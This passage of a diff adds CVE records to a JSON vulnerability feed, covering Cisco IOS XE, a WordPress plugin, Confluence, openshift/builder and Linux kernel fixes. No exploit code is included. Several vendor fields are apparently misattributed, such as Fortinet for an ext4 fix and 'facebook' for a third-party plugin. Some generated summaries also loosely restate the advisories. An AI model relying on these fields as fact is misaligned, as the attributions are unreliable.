+        "description": "A vulnerability in the web-based Cisco IOx application hosting environment management interface of Cisco IOS XE Software could allow an authenticated, remote attacker to conduct a stored cross-site scripting (XSS) attack against a user of the web-based management interface of an affected device.\r\n\r This vulnerability is due to insufficient validation of user-supplied input. An attacker could exploit this vulnerability by injecting malicious code into specific pages of the interface. A successful exploit could allow the attacker to execute arbitrary script code in the context of the affected interface or access sensitive, browser-based information. To exploit this vulnerability, the attacker must have valid administrative credentials.",
+        "description_llm": "A vulnerability in the web-based Cisco IOx application hosting environment management interface of Cisco IOS XE Software could allow an authenticated, remote attacker to conduct a stored cross-site scripting (XSS) attack against a user of the web-based management interface of an affected device.",
+        "id": "CVE-2026-20112",
+        "known_exploited": false,
+        "last_modified": "2026-03-25T16:16:15.140000+00:00",
+        "poc_available": false,
+        "poc_references": [],
+        "published": "2026-03-25T16:16:15.140000+00:00",
+        "references_count": 1,
+        "score": {
+          "base": 4.8
+        },
+        "severity": "MEDIUM"
+      }
+    },
+    {
+      "@timestamp": "2026-03-25T16:16:15.637000+00:00",
+      "modified_only": false,
+      "references": [
+        {
+          "tags": [],
+          "url": "https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-iox-crlf-NvgKTKJZ"
+        }
+      ],
+      "source": {
+        "discovery_url": null,
+        "type": "nvd_published",
+        "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-20113",
+        "verified": true
+      },
+      "vendor": {
+        "name": "Cisco"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "Cisco IOS XE Software"
+          }
+        ],
+        "description": "A vulnerability in the web-based Cisco IOx application hosting environment management interface of Cisco IOS XE Software could allow an unauthenticated, remote attacker to perform a carriage return line feed (CRLF) injection attack against a user.\r\n\r This vulnerability is due to insufficient validation of user input. An attacker could exploit this vulnerability by sending crafted packets to an affected device. A successful exploit could allow the attacker to arbitrarily inject log entries, manipulate the structure of log files, or obscure legitimate log events.",
+        "description_llm": "A vulnerability in the web-based Cisco IOx application hosting environment management interface of Cisco IOS XE Software could allow an unauthenticated, remote attacker to perform a carriage return line feed (CRLF) injection attack against a user. This vulnerability is due to insufficient validation of user input.",
+        "id": "CVE-2026-20113",
+        "known_exploited": false,
+        "last_modified": "2026-03-25T16:16:15.637000+00:00",
+        "poc_available": false,
+        "poc_references": [],
+        "published": "2026-03-25T16:16:15.637000+00:00",
+        "references_count": 1,
+        "score": {
+          "base": 5.3
+        },
+        "severity": "MEDIUM"
+      }
+    },
+    {
+      "@timestamp": "2026-03-25T16:16:16.117000+00:00",
+      "modified_only": false,
+      "references": [
+        {
+          "tags": [],
+          "url": "https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-iosxe-lobby-privesc-KwxBqJy"
+        }
+      ],
+      "source": {
+        "discovery_url": null,
+        "type": "nvd_published",
+        "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-20114",
+        "verified": true
+      },
+      "vendor": {
+        "name": "Cisco"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "Cisco IOS XE Software"
+          }
+        ],
+        "description": "A vulnerability in the Lobby Ambassador web-based management API of Cisco IOS XE Software could allow an authenticated, remote attacker to elevate their privileges and access management APIs that would not normally be available for Lobby Ambassador users. \r\n\r This vulnerability exists because parameters that are received by an API endpoint are not sufficiently validated. An attacker could exploit this vulnerability by authenticating as a Lobby Ambassador user and sending a crafted HTTP request to an affected device. A successful exploit could allow the attacker to create a new user with privilege level 1 access to the web-based management API. The attacker would then be able to access the device with these new credentials and privileges.",
+        "description_llm": "A vulnerability in the Lobby Ambassador web-based management API of Cisco IOS XE Software could allow an authenticated, remote attacker to elevate their privileges and access management APIs that would not normally be available for Lobby Ambassador users. This vulnerability exists because parameters that are received by an API endpoint are not sufficiently validated.",
+        "id": "CVE-2026-20114",
+        "known_exploited": false,
+        "last_modified": "2026-03-25T16:16:16.117000+00:00",
+        "poc_available": false,
+        "poc_references": [],
+        "published": "2026-03-25T16:16:16.117000+00:00",
+        "references_count": 1,
+        "score": {
+          "base": 5.4
+        },
+        "severity": "MEDIUM"
+      }
+    },
+    {
+      "@timestamp": "2026-03-25T16:16:16.533000+00:00",
+      "modified_only": false,
+      "references": [
+        {
+          "tags": [],
+          "url": "https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-iosxe_infodis-6J847uEB"
+        }
+      ],
+      "source": {
+        "discovery_url": null,
+        "type": "nvd_published",
+        "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-20115",
+        "verified": true
+      },
+      "vendor": {
+        "name": "Cisco"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "Cisco IOS XE Software"
+          }
+        ],
+        "description": "A vulnerability in Cisco IOS XE Software for Cisco Meraki could allow a remote, unauthenticated attacker to view confidential device information.\r\n\r This vulnerability is due to a device configuration upload being performed over an insecure tunnel. An attacker could exploit this vulnerability by conducting an on-path attack between the affected device and the Cisco Meraki Dashboard. A successful exploit could allow the attacker to view sensitive device configuration information.",
+        "description_llm": "A vulnerability in Cisco IOS XE Software for Cisco Meraki allows a remote, unauthenticated attacker to view confidential device information due to an insecure tunnel used for device configuration upload.",
+        "id": "CVE-2026-20115",
+        "known_exploited": false,
+        "last_modified": "2026-03-25T16:16:16.533000+00:00",
+        "poc_available": false,
+        "poc_references": [],
+        "published": "2026-03-25T16:16:16.533000+00:00",
+        "references_count": 1,
+        "score": {
+          "base": 6.1
+        },
+        "severity": "MEDIUM"
+      }
+    },
+    {
+      "@timestamp": "2026-03-25T16:16:16.750000+00:00",
+      "modified_only": false,
+      "references": [
+        {
+          "tags": [],
+          "url": "https://sec.cloudapps.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-ios-http-dos-sbv8XRpL"
+        }
+      ],
+      "source": {
+        "discovery_url": null,
+        "type": "nvd_published",
+        "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-20125",
+        "verified": true
+      },
+      "vendor": {
+        "name": "Cisco"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "Cisco IOS Software",
+            "version": "Release 3E"
+          },
+          {
+            "product": "Cisco IOS XE Software",
+            "version": "Release 3E"
+          }
+        ],
+        "description": "A vulnerability in the HTTP Server feature of Cisco IOS Software and Cisco IOS XE Software Release 3E could allow an authenticated, remote attacker to cause an affected device to reload unexpectedly, resulting in a denial of service (DoS) condition.\r\n\r This vulnerability is due to improper validation of user-supplied input. An attacker could exploit this vulnerability by sending malformed HTTP requests to an affected device. A successful exploit could allow the attacker to cause a watchdog timer to expire and the device to reload, resulting in a DoS condition. To exploit this vulnerability, the attacker must have a valid user account.",
+        "description_llm": "A vulnerability in the HTTP Server feature of Cisco IOS Software and Cisco IOS XE Software Release 3E could allow an authenticated, remote attacker to cause an affected device to reload unexpectedly, resulting in a denial of service (DoS) condition.",
+        "id": "CVE-2026-20125",
+        "known_exploited": false,
+        "last_modified": "2026-03-25T16:16:16.750000+00:00",
+        "poc_available": false,
+        "poc_references": [],
+        "published": "2026-03-25T16:16:16.750000+00:00",
+        "references_count": 1,
+        "score": {
+          "base": 7.7
+        },
+        "severity": "HIGH"
+      }
+    },
+    {
+      "@timestamp": "2026-03-25T17:17:00.693000+00:00",
+      "modified_only": true,
+      "references": [
+        {
+          "tags": [],
+          "url": "https://patchstack.com/database/Wordpress/Plugin/wp-facebook-reviews/vulnerability/wordpress-wp-review-slider-plugin-13-9-cross-site-scripting-xss-vulnerability?_s_id=cve"
+        }
+      ],
+      "source": {
+        "discovery_url": null,
+        "type": "nvd_published",
+        "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-32491",
+        "verified": true
+      },
+      "vendor": {
+        "name": "facebook"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "WP Review Slider",
+            "version": "<=13.9"
+          }
+        ],
+        "description": "Improper Neutralization of Input During Web Page Generation ('Cross-site Scripting') vulnerability in jgwhite33 WP Review Slider wp-facebook-reviews allows Stored XSS.This issue affects WP Review Slider: from n/a through <= 13.9.",
+        "description_llm": "Improper Neutralization of Input During Web Page Generation ('Cross-site Scripting') vulnerability in jgwhite33 WP Review Slider wp-facebook-reviews allows Stored XSS.",
+        "id": "CVE-2026-32491",
+        "known_exploited": false,
+        "last_modified": "2026-03-25T21:16:42.163000+00:00",
+        "poc_available": false,
+        "poc_references": [],
+        "published": "2026-03-25T17:17:00.693000+00:00",
+        "references_count": 1,
+        "score": {
+          "base": 6.5
+        },
+        "severity": "MEDIUM"
+      }
+    },
+    {
+      "@timestamp": "2023-10-04T14:15:10.440000+00:00",
+      "modified_only": true,
+      "references": [
+        {
+          "tags": [
+            "Exploit",
+            "Third Party Advisory",
+            "VDB Entry"
+          ],
+          "url": "http://packetstormsecurity.com/files/175225/Atlassian-Confluence-Unauthenticated-Remote-Code-Execution.html"
+        },
+        {
+          "tags": [
+            "Vendor Advisory"
+          ],
+          "url": "https://confluence.atlassian.com/display/KB/FAQ+for+CVE-2023-22515"
+        },
+        {
+          "tags": [
+            "Vendor Advisory"
+          ],
+          "url": "https://confluence.atlassian.com/pages/viewpage.action?pageId=1295682276"
+        },
+        {
+          "tags": [
+            "Issue Tracking",
+            "Vendor Advisory"
+          ],
+          "url": "https://jira.atlassian.com/browse/CONFSERVER-92475"
+        },
+        {
+          "tags": [
+            "Exploit",
+            "Third Party Advisory",
+            "VDB Entry"
+          ],
+          "url": "http://packetstormsecurity.com/files/175225/Atlassian-Confluence-Unauthenticated-Remote-Code-Execution.html"
+        },
+        {
+          "tags": [
+            "Vendor Advisory"
+          ],
+          "url": "https://confluence.atlassian.com/display/KB/FAQ+for+CVE-2023-22515"
+        },
+        {
+          "tags": [
+            "Vendor Advisory"
+          ],
+          "url": "https://confluence.atlassian.com/pages/viewpage.action?pageId=1295682276"
+        },
+        {
+          "tags": [
+            "Issue Tracking",
+            "Vendor Advisory"
+          ],
+          "url": "https://jira.atlassian.com/browse/CONFSERVER-92475"
+        },
+        {
+          "tags": [
+            "US Government Resource"
+          ],
+          "url": "https://www.cisa.gov/known-exploited-vulnerabilities-catalog?field_cve=CVE-2023-22515"
+        }
+      ],
+      "source": {
+        "discovery_url": null,
+        "type": "nvd_modified",
+        "url": "https://nvd.nist.gov/vuln/detail/CVE-2023-22515",
+        "verified": true
+      },
+      "vendor": {
+        "name": "Atlassian"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "Confluence Data Center"
+          },
+          {
+            "product": "Confluence Server"
+          }
+        ],
+        "description": "Atlassian has been made aware of an issue reported by a handful of customers where external attackers may have exploited a previously unknown vulnerability in publicly accessible Confluence Data Center and Server instances to create unauthorized Confluence administrator accounts and access Confluence instances. \r\n\r\nAtlassian Cloud sites are not affected by this vulnerability. If your Confluence site is accessed via an atlassian.net domain, it is hosted by Atlassian and is not vulnerable to this issue.",
+        "description_llm": "An issue reported by customers where external attackers may have exploited a previously unknown vulnerability in publicly accessible Confluence Data Center and Server instances.",
+        "id": "CVE-2023-22515",
+        "known_exploited": true,
+        "last_modified": "2026-03-25T17:40:00.140000+00:00",
+        "poc_available": true,
+        "poc_references": [
+          "http://packetstormsecurity.com/files/175225/Atlassian-Confluence-Unauthenticated-Remote-Code-Execution.html",
+          "https://www.cisa.gov/known-exploited-vulnerabilities-catalog?field_cve=CVE-2023-22515"
+        ],
+        "published": "2023-10-04T14:15:10.440000+00:00",
+        "references_count": 9,
+        "score": {
+          "base": 9.8
+        },
+        "severity": "CRITICAL"
+      }
+    },
+    {
+      "@timestamp": "2024-09-17T00:15:52.757000+00:00",
+      "modified_only": true,
+      "references": [
+        {
+          "tags": [],
+          "url": "https://access.redhat.com/errata/RHSA-2024:3718"
+        },
+        {
+          "tags": [],
+          "url": "https://access.redhat.com/errata/RHSA-2024:6685"
+        },
+        {
+          "tags": [],
+          "url": "https://access.redhat.com/errata/RHSA-2024:6687"
+        },
+        {
+          "tags": [],
+          "url": "https://access.redhat.com/errata/RHSA-2024:6689"
+        },
+        {
+          "tags": [],
+          "url": "https://access.redhat.com/errata/RHSA-2024:6691"
+        },
+        {
+          "tags": [],
+          "url": "https://access.redhat.com/errata/RHSA-2024:6705"
+        },
+        {
+          "tags": [],
+          "url": "https://access.redhat.com/security/cve/CVE-2024-7387"
+        },
+        {
+          "tags": [],
+          "url": "https://bugzilla.redhat.com/show_bug.cgi?id=2302259"
+        },
+        {
+          "tags": [],
+          "url": "https://github.com/openshift/builder/commit/0b62633adfa2836465202bc851885e078ec888d1"
+        },
+        {
+          "tags": [],
+          "url": "https://stuxxn.github.io/advisory/2024/10/02/openshift-build-docker-priv-esc.html"
+        }
+      ],
+      "source": {
+        "discovery_url": null,
+        "type": "nvd_modified",
+        "url": "https://nvd.nist.gov/vuln/detail/CVE-2024-7387",
+        "verified": true
+      },
+      "vendor": {
+        "name": "docker"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "openshift/builder"
+          }
+        ],
+        "description": "A flaw was found in openshift/builder. This vulnerability allows command injection via path traversal, where a malicious user can execute arbitrary commands on the OpenShift node running the builder container. When using the \u201cDocker\u201d strategy, executable files inside the privileged build container can be overridden using the `spec.source.secrets.secret.destinationDir` attribute of the `BuildConfig` definition. An attacker running code in a privileged container could escalate their permissions on the node running the container.",
+        "description_llm": "A flaw was found in openshift/builder allowing command injection via path traversal, enabling arbitrary command execution on the OpenShift node.",
+        "id": "CVE-2024-7387",
+        "known_exploited": false,
+        "last_modified": "2026-03-24T17:16:25.613000+00:00",
+        "poc_available": true,
+        "poc_references": [
+          "https://github.com/openshift/builder/commit/0b62633adfa2836465202bc851885e078ec888d1"
+        ],
+        "published": "2024-09-17T00:15:52.757000+00:00",
+        "references_count": 10,
+        "score": {
+          "base": 9.1
+        },
+        "severity": "CRITICAL"
+      }
+    },
+    {
+      "@timestamp": "2025-10-01T12:15:57.710000+00:00",
+      "modified_only": true,
+      "references": [
+        {
+          "tags": [
+            "Patch"
+          ],
+          "url": "https://git.kernel.org/stable/c/1a541999f31fcb10ea50eba2a563e6c451fd5c7d"
+        },
+        {
+          "tags": [
+            "Patch"
+          ],
+          "url": "https://git.kernel.org/stable/c/25bd0c7def04a272f8e89b36971712fe29c6e438"
+        },
+        {
+          "tags": [
+            "Patch"
+          ],
+          "url": "https://git.kernel.org/stable/c/52c7b41ad6ee53222f4ee2f0c099a6ed8291a168"
+        },
+        {
+          "tags": [
+            "Patch"
+          ],
+          "url": "https://git.kernel.org/stable/c/59f10a05b5c7b675256a66e3161741239889ff80"
+        }
+      ],
+      "source": {
+        "discovery_url": null,
+        "type": "nvd_modified",
+        "url": "https://nvd.nist.gov/vuln/detail/CVE-2023-53530",
+        "verified": true
+      },
+      "vendor": {
+        "name": "NetApp"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "Linux kernel"
+          }
+        ],
+        "description": "In the Linux kernel, the following vulnerability has been resolved:\n\nscsi: qla2xxx: Use raw_smp_processor_id() instead of smp_processor_id()\n\nThe following call trace was observed:\n\nlocalhost kernel: nvme nvme0: NVME-FC{0}: controller connect complete\nlocalhost kernel: BUG: using smp_processor_id() in preemptible [00000000] code: kworker/u129:4/75092\nlocalhost kernel: nvme nvme0: NVME-FC{0}: new ctrl: NQN \"nqn.1992-08.com.netapp:sn.b42d198afb4d11ecad6d00a098d6abfa:subsystem.PR_Channel2022_RH84_subsystem_291\"\nlocalhost kernel: caller is qla_nvme_post_cmd+0x216/0x1380 [qla2xxx]\nlocalhost kernel: CPU: 6 PID: 75092 Comm: kworker/u129:4 Kdump: loaded Tainted: G    B   W  OE    --------- ---  5.14.0-70.22.1.el9_0.x86_64+debug #1\nlocalhost kernel: Hardware name: HPE ProLiant XL420 Gen10/ProLiant XL420 Gen10, BIOS U39 01/13/2022\nlocalhost kernel: Workqueue: nvme-wq nvme_async_event_work [nvme_core]\nlocalhost kernel: Call Trace:\nlocalhost kernel: dump_stack_lvl+0x57/0x7d\nlocalhost kernel: check_preemption_disabled+0xc8/0xd0\nlocalhost kernel: qla_nvme_post_cmd+0x216/0x1380 [qla2xxx]\n\nUse raw_smp_processor_id() instead of smp_processor_id().\n\nAlso use queue_work() across the driver instead of queue_work_on() thus\navoiding usage of smp_processor_id() when CONFIG_DEBUG_PREEMPT is enabled.",
+        "description_llm": "A vulnerability in the Linux kernel has been resolved by using raw_smp_processor_id() instead of smp_processor_id(). Additionally, queue_work() should be used across the driver instead of queue_work_on() to avoid usage of smp_processor_id() when CONFIG_DEBUG_PREEMPT is enabled.",
+        "id": "CVE-2023-53530",
+        "known_exploited": false,
+        "last_modified": "2026-03-25T00:50:16.470000+00:00",
+        "poc_available": false,
+        "poc_references": [],
+        "published": "2025-10-01T12:15:57.710000+00:00",
+        "references_count": 4,
+        "score": {
+          "base": 5.5
+        },
+        "severity": "MEDIUM"
+      }
+    },
+    {
+      "@timestamp": "2025-12-04T16:16:20.053000+00:00",
+      "modified_only": true,
+      "references": [
+        {
+          "tags": [],
+          "url": "https://git.kernel.org/stable/c/0a2c5495b6d1ecb0fa18ef6631450f391a888256"
+        },
+        {
+          "tags": [],
+          "url": "https://git.kernel.org/stable/c/33f64600a12055219bda38b55320c62cdeda9167"
+        },
+        {
+          "tags": [],
+          "url": "https://git.kernel.org/stable/c/3d78e8e01251da032a5f7cbc9728e4ab1a5a5464"
+        },
+        {
+          "tags": [],
+          "url": "https://git.kernel.org/stable/c/48ae433c6cc6985f647b1b37d8bb002972cf9bdb"
+        },
+        {
+          "tags": [],
+          "url": "https://git.kernel.org/stable/c/60ba31330faf5677e2eebef7eac62ea9e42a200d"
+        },
+        {
+          "tags": [],
+          "url": "https://git.kernel.org/stable/c/9610a2c162ef729a3988213a4604376e492f6f44"
+        },
+        {
+          "tags": [],
+          "url": "https://git.kernel.org/stable/c/fbd5741a556eaaa63d0908132ca79d335b58b1cd"
+        }
+      ],
+      "source": {
+        "discovery_url": null,
+        "type": "nvd_modified",
+        "url": "https://nvd.nist.gov/vuln/detail/CVE-2025-40261",
+        "verified": true
+      },
+      "vendor": {
+        "name": "Dell"
+      },
+      "vulnerability": {
+        "description": "In the Linux kernel, the following vulnerability has been resolved:\n\nnvme: nvme-fc: Ensure ->ioerr_work is cancelled in nvme_fc_delete_ctrl()\n\nnvme_fc_delete_assocation() waits for pending I/O to complete before\nreturning, and an error can cause ->ioerr_work to be queued after\ncancel_work_sync() had been called.  Move the call to cancel_work_sync() to\nbe after nvme_fc_delete_association() to ensure ->ioerr_work is not running\nwhen the nvme_fc_ctrl object is freed.  Otherwise the following can occur:\n\n[ 1135.911754] list_del corruption, ff2d24c8093f31f8->next is NULL\n[ 1135.917705] ------------[ cut here ]------------\n[ 1135.922336] kernel BUG at lib/list_debug.c:52!\n[ 1135.926784] Oops: invalid opcode: 0000 [#1] SMP NOPTI\n[ 1135.931851] CPU: 48 UID: 0 PID: 726 Comm: kworker/u449:23 Kdump: loaded Not tainted 6.12.0 #1 PREEMPT(voluntary)\n[ 1135.943490] Hardware name: Dell Inc. PowerEdge R660/0HGTK9, BIOS 2.5.4 01/16/2025\n[ 1135.950969] Workqueue:  0x0 (nvme-wq)\n[ 1135.954673] RIP: 0010:__list_del_entry_valid_or_report.cold+0xf/0x6f\n[ 1135.961041] Code: c7 c7 98 68 72 94 e8 26 45 fe ff 0f 0b 48 c7 c7 70 68 72 94 e8 18 45 fe ff 0f 0b 48 89 fe 48 c7 c7 80 69 72 94 e8 07 45 fe ff <0f> 0b 48 89 d1 48 c7 c7 a0 6a 72 94 48 89 c2 e8 f3 44 fe ff 0f 0b\n[ 1135.979788] RSP: 0018:ff579b19482d3e50 EFLAGS: 00010046\n[ 1135.985015] RAX: 0000000000000033 RBX: ff2d24c8093f31f0 RCX: 0000000000000000\n[ 1135.992148] RDX: 0000000000000000 RSI: ff2d24d6bfa1d0c0 RDI: ff2d24d6bfa1d0c0\n[ 1135.999278] RBP: ff2d24c8093f31f8 R08: 0000000000000000 R09: ffffffff951e2b08\n[ 1136.006413] R10: ffffffff95122ac8 R11: 0000000000000003 R12: ff2d24c78697c100\n[ 1136.013546] R13: fffffffffffffff8 R14: 0000000000000000 R15: ff2d24c78697c0c0\n[ 1136.020677] FS:  0000000000000000(0000) GS:ff2d24d6bfa00000(0000) knlGS:0000000000000000\n[ 1136.028765] CS:  0010 DS: 0000 ES: 0000 CR0: 0000000080050033\n[ 1136.034510] CR2: 00007fd207f90b80 CR3: 000000163ea22003 CR4: 0000000000f73ef0\n[ 1136.041641] DR0: 0000000000000000 DR1: 0000000000000000 DR2: 0000000000000000\n[ 1136.048776] DR3: 0000000000000000 DR6: 00000000fffe07f0 DR7: 0000000000000400\n[ 1136.055910] PKRU: 55555554\n[ 1136.058623] Call Trace:\n[ 1136.061074]  <TASK>\n[ 1136.063179]  ? show_trace_log_lvl+0x1b0/0x2f0\n[ 1136.067540]  ? show_trace_log_lvl+0x1b0/0x2f0\n[ 1136.071898]  ? move_linked_works+0x4a/0xa0\n[ 1136.075998]  ? __list_del_entry_valid_or_report.cold+0xf/0x6f\n[ 1136.081744]  ? __die_body.cold+0x8/0x12\n[ 1136.085584]  ? die+0x2e/0x50\n[ 1136.088469]  ? do_trap+0xca/0x110\n[ 1136.091789]  ? do_error_trap+0x65/0x80\n[ 1136.095543]  ? __list_del_entry_valid_or_report.cold+0xf/0x6f\n[ 1136.101289]  ? exc_invalid_op+0x50/0x70\n[ 1136.105127]  ? __list_del_entry_valid_or_report.cold+0xf/0x6f\n[ 1136.110874]  ? asm_exc_invalid_op+0x1a/0x20\n[ 1136.115059]  ? __list_del_entry_valid_or_report.cold+0xf/0x6f\n[ 1136.120806]  move_linked_works+0x4a/0xa0\n[ 1136.124733]  worker_thread+0x216/0x3a0\n[ 1136.128485]  ? __pfx_worker_thread+0x10/0x10\n[ 1136.132758]  kthread+0xfa/0x240\n[ 1136.135904]  ? __pfx_kthread+0x10/0x10\n[ 1136.139657]  ret_from_fork+0x31/0x50\n[ 1136.143236]  ? __pfx_kthread+0x10/0x10\n[ 1136.146988]  ret_from_fork_asm+0x1a/0x30\n[ 1136.150915]  </TASK>",
+        "description_llm": "A vulnerability in the Linux kernel has been resolved by ensuring that ->ioerr_work is cancelled in nvme_fc_delete_ctrl().",
+        "id": "CVE-2025-40261",
+        "known_exploited": false,
+        "last_modified": "2026-03-25T11:16:13.327000+00:00",
+        "poc_available": false,
+        "poc_references": [],
+        "published": "2025-12-04T16:16:20.053000+00:00",
+        "references_count": 7,
+        "score": {
+          "base": null
+        },
+        "severity": null
+      }
+    },
+    {
+      "@timestamp": "2026-01-13T16:16:10.030000+00:00",
+      "modified_only": true,
+      "references": [
+        {
+          "tags": [
+            "Patch"
+          ],
+          "url": "https://git.kernel.org/stable/c/79cab730dbaaac03b946c7f5681bd08c986e2abd"
+        },
+        {
+          "tags": [
+            "Patch"
+          ],
+          "url": "https://git.kernel.org/stable/c/cf7ae870560b988247a4bbbe5399edd326632680"
+        },
+        {
+          "tags": [
+            "Patch"
+          ],
+          "url": "https://git.kernel.org/stable/c/db4c26adf7117b1a4431d1197ae7109fee3230ad"
+        },
+        {
+          "tags": [
+            "Patch"
+          ],
+          "url": "https://git.kernel.org/stable/c/e44c42c830b7ab36e3a3a86321c619f24def5206"
+        }
+      ],
+      "source": {
+        "discovery_url": null,
+        "type": "nvd_modified",
+        "url": "https://nvd.nist.gov/vuln/detail/CVE-2025-71101",
+        "verified": true
+      },
+      "vendor": {
+        "name": "HP"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "hp-bioscfg"
+          }
+        ],
+        "description": "In the Linux kernel, the following vulnerability has been resolved:\n\nplatform/x86: hp-bioscfg: Fix out-of-bounds array access in ACPI package parsing\n\nThe hp_populate_*_elements_from_package() functions in the hp-bioscfg\ndriver contain out-of-bounds array access vulnerabilities.\n\nThese functions parse ACPI packages into internal data structures using\na for loop with index variable 'elem' that iterates through\nenum_obj/integer_obj/order_obj/password_obj/string_obj arrays.\n\nWhen processing multi-element fields like PREREQUISITES and\nENUM_POSSIBLE_VALUES, these functions read multiple consecutive array\nelements using expressions like 'enum_obj[elem + reqs]' and\n'enum_obj[elem + pos_values]' within nested loops.\n\nThe bug is that the bounds check only validated elem, but did not consider\nthe additional offset when accessing elem + reqs or elem + pos_values.\n\nThe fix changes the bounds check to validate the actual accessed index.",
+        "description_llm": "A vulnerability in the Linux kernel's hp-bioscfg driver allows out-of-bounds array access, which can be exploited by parsing ACPI packages.",
+        "id": "CVE-2025-71101",
+        "known_exploited": false,
+        "last_modified": "2026-03-25T18:56:12.130000+00:00",
+        "poc_available": false,
+        "poc_references": [],
+        "published": "2026-01-13T16:16:10.030000+00:00",
+        "references_count": 4,
+        "score": {
+          "base": 7.1
+        },
+        "severity": "HIGH"
+      }
+    },
+    {
+      "@timestamp": "2026-01-14T15:16:01.800000+00:00",
+      "modified_only": true,
+      "references": [
+        {
+          "tags": [
+            "Patch"
+          ],
+          "url": "https://git.kernel.org/stable/c/4d0858bbeea12a50bfb32137f74d4b74917ebadd"
+        },
+        {
+          "tags": [
+            "Patch"
+          ],
+          "url": "https://git.kernel.org/stable/c/60560d13ff368415c96a0c1247bea16d427c0641"
+        },
+        {
+          "tags": [
+            "Patch"
+          ],
+          "url": "https://git.kernel.org/stable/c/7a146f34e5be96330467397c9fd9d3d851b2cbbe"
+        },
+        {
+          "tags": [
+            "Patch"
+          ],
+          "url": "https://git.kernel.org/stable/c/845a92b74cf7a730200532ecb4482981cec9d006"
+        },
+        {
+          "tags": [
+            "Patch"
+          ],
+          "url": "https://git.kernel.org/stable/c/c8f810e20f4bbe50b49f73429d9fa6efad00623e"
+        },
+        {
+          "tags": [
+            "Patch"
+          ],
+          "url": "https://git.kernel.org/stable/c/dca7da244349eef4d78527cafc0bf80816b261f5"
+        },
+        {
+          "tags": [
+            "Patch"
+          ],
+          "url": "https://git.kernel.org/stable/c/e09fd2eb6d4c993ee9eaae556cb51e30ec1042df"
+        }
+      ],
+      "source": {
+        "discovery_url": null,
+        "type": "nvd_modified",
+        "url": "https://nvd.nist.gov/vuln/detail/CVE-2025-71121",
+        "verified": true
+      },
+      "vendor": {
+        "name": "HP"
+      },
+      "vulnerability": {
+        "affected_software": [
+          {
+            "product": "Linux kernel"
+          }
+        ],
+        "description": "In the Linux kernel, the following vulnerability has been resolved:\n\nparisc: Do not reprogram affinitiy on ASP chip\n\nThe ASP chip is a very old variant of the GSP chip and is used e.g. in\nHP 730 workstations. When trying to reprogram the affinity it will crash\nwith a HPMC as the relevant registers don't seem to be at the usual\nlocation.  Let's avoid the crash by checking the sversion. Also note,\nthat reprogramming isn't necessary either, as the HP730 is a just a\nsingle-CPU machine.",
+        "description_llm": "A vulnerability in the Linux kernel's parisc module causes it to crash when trying to reprogram affinity on an ASP chip. This issue affects HP 730 workstations, which are single-CPU machines and do not need affinity reprogramming.",
+        "id": "CVE-2025-71121",
+        "known_exploited": false,
+        "last_modified": "2026-03-25T18:37:36.883000+00:00",
+        "poc_available": false,
+        "poc_references": [],
+        "published": "2026-01-14T15:16:01.800000+00:00",
+        "references_count": 7,
+        "score": {
+          "base": 5.5
+        },
+        "severity": "MEDIUM"
+      }
+    },
+    {
+      "@timestamp": "2026-01-14T15:16:02+00:00",
+      "modified_only": true,
+      "references": [
+        {
+          "tags": [
+            "Patch"
+          ],
+          "url": "https://git.kernel.org/stable/c/52ac96c4a2dd7bc47666000440b0602d9742e820"
+        },
+        {
+          "tags": [
+            "Patch"
+          ],
+          "url": "https://git.kernel.org/stable/c/5bbacbbf1ca4419861dca3c6b82707c10e9c021c"
+        },
+        {
+          "tags": [
+            "Patch"
+          ],
+          "url": "https://git.kernel.org/stable/c/6e37143560e37869d51b7d9e0ac61fc48895f8a0"
+        },
+        {
+          "tags": [
+            "Patch"
+          ],
+          "url": "https://git.kernel.org/stable/c/902ca2356f1e3ec5355c5808ad5d3f9d0095b0cc"
+        },
+        {
+          "tags": [
+            "Patch"
+          ],
+          "url": "https://git.kernel.org/stable/c/db9ee13fab0267eccf6544ee35b16c9522db9aac"
+        },
+        {
+          "tags": [
+            "Patch"
+          ],
+          "url": "https://git.kernel.org/stable/c/ee5a977b4e771cc181f39d504426dbd31ed701cc"
+        }
+      ],
+      "source": {
+        "discovery_url": null,
+        "type": "nvd_modified",
+        "url": "https://nvd.nist.gov/vuln/detail/CVE-2025-71123",
+        "verified": true
+      },
+      "vendor": {
+        "name": "Fortinet"
+      },
+      "vulnerability": {
+        "description": "In the Linux kernel, the following vulnerability has been resolved:\n\next4: fix string copying in parse_apply_sb_mount_options()\n\nstrscpy_pad() can't be used to copy a non-NUL-term string into a NUL-term\nstring of possibly bigger size.  Commit 0efc5990bca5 (\"string.h: Introduce\nmemtostr() and memtostr_pad()\") provides additional information in that\nregard.  So if this happens, the following warning is observed:\n\nstrnlen: detected buffer overflow: 65 byte read of buffer size 64\nWARNING: CPU: 0 PID: 28655 at lib/string_helpers.c:1032 __fortify_report+0x96/0xc0 lib/string_helpers.c:1032\nModules linked in:\nCPU: 0 UID: 0 PID: 28655 Comm: syz-executor.3 Not tainted 6.12.54-syzkaller-00144-g5f0270f1ba00 #0\nHardware name: QEMU Standard PC (i440FX + PIIX, 1996), BIOS 1.16.3-debian-1.16.3-2 04/01/2014\nRIP: 0010:__fortify_report+0x96/0xc0 lib/string_helpers.c:1032\nCall Trace:\n <TASK>\n __fortify_panic+0x1f/0x30 lib/string_helpers.c:1039\n strnlen include/linux/fortify-string.h:235 [inline]\n sized_strscpy include/linux/fortify-string.h:309 [inline]\n parse_apply_sb_mount_options fs/ext4/super.c:2504 [inline]\n __ext4_fill_super fs/ext4/super.c:5261 [inline]\n 